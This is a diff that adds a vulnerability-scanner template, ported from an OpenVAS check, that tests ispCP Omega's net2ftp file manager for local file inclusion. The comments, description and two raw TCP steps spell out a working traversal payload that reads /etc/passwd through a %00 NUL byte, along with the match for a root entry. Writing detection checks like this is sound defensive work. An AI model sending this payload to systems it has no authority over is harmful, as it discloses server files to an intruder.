@@ -1,0 +1,124 @@
+# ispCP Omega — net2ftp skin directory local file inclusion
+#
+# The net2ftp file manager bundled with ispCP Omega (tools/filemanager) includes a skin template from the directory
+# named in net2ftp_globals[application_skinsdir] and appends a suffix that a NUL byte cuts off, so a traversal ending
+# in %00 includes any file readable by the web server.
+#
+# Detection (benign real-exploitation proof, QoD 75): under /ispcp and the web root, index.php must carry the
+# "Powered by ... ispCP Omega" footer; the feed then sends, verbatim with tcp_connect (HTTP clients normalise the
+# path), GET tools/filemanager/skins/mobile/admin1.template.php?net2ftp_globals[application_skinsdir]=../../../../../../../../../../../etc/passwd%00
+# and requires a "root:...:0:0:" line at the
+# start of a line in the 200 reply. Control: the same traversal through a random absent directory must NOT return
+# it, so blanket responders and honeypots keyed on the file name are not reported. The file content is never put in
+# the finding. Read-only.
+#
+# Ported from OpenVAS/Greenbone NVT 2010/gb_ispcp_38644.nasl (GPL-2.0-only).
+# Improvement over the NASL: HTTP 200 required, a line-anchored match and an absent-directory control.
+uid: 995af5a1-09c0-4a80-8c42-c0e5d6bba2eb
+name: "ispCP Omega net2ftp skin directory file inclusion"
+description: |
+  Tests ispCP Omega for the local file inclusion in the net2ftp_globals[application_skinsdir] parameter of the
+  bundled net2ftp file manager.
+
+  Under /ispcp and the web root, the feed requires the ispCP Omega footer on index.php, then requests
+  tools/filemanager/skins/mobile/admin1.template.php with a skin directory of ../ steps leading to /etc/passwd followed by a
+  NUL byte, sent verbatim so the path is not normalised, and requires an HTTP 200 reply carrying a root account entry. The same request through
+  a random absent directory must not return it, so a server that answers every request alike is not reported.
+  Only the presence of the root entry is checked; the file content is not recorded.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [ispcp, net2ftp, php, lfi, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2010/gb_ispcp_38644.nasl (GPL-2.0-only)
+  - "https://www.securityfocus.com/bid/38644"
+
+steps:
+  - id: tok
+    action: script
+    code: '"noctis-absent-" + rand_hex(6)'
+    store_as: tok
+
+  - id: init-home
+    action: set_var
+    var_name: home
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["/ispcp", ""]
+      var: adir
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {connected: false, banner: ""}
+
+  - id: home
+    action: http_request
+    method: GET
+    path: "{{adir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: home
+
+  - id: fp
+    action: script
+    code: |
+      let hb = if type_of(home.body) == "string" { home.body } else { "" };
+      home.status == 200 && ereg("(?i)Powered by <a[^>]+>ispCP Omega", hb)
+    store_as: gated
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{adir}}/tools/filemanager/skins/mobile/admin1.template.php?net2ftp_globals[application_skinsdir]=../../../../../../../../../../../etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    condition: "gated"
+    timeout_secs: 10
+    store_as: probe
+
+  - id: probe-check
+    action: script
+    code: |
+      let b = if type_of(probe.banner) == "string" { probe.banner } else { "" };
+      gated && probe.connected == true && ereg("^HTTP/1\\.[01] 200", b) && ereg("(?m)^root:[^\\r\\n]*:0:0:", b)
+    store_as: hit
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{adir}}/tools/filemanager/skins/mobile/admin1.template.php?net2ftp_globals[application_skinsdir]=../../../../../../../../../../../{{tok}}/etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    condition: "hit"
+    timeout_secs: 10
+    store_as: ctrl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctrl.banner) == "string" { ctrl.banner } else { "" };
+      #{ ok: hit && ctrl.connected == true && !ereg("(?m)^root:[^\\r\\n]*:0:0:", b) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "ispCP Omega net2ftp skin directory file inclusion"
+        description: "The net2ftp_globals[application_skinsdir] parameter of the bundled file manager was traversed to /etc/passwd with a trailing NUL byte and the reply carried a root account entry, while the same request through an absent directory did not: arbitrary files readable by the web server can be included and disclosed."
+        remediation: "Update ispCP Omega to a release that validates the net2ftp skin directory, or remove the bundled file manager."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{adir}}/tools/filemanager/skins/mobile/admin1.template.php?net2ftp_globals[application_skinsdir]=../../../../../../../../../../../etc/passwd%00 returned a root account entry; the same request through an absent directory did not"
+      stop: true
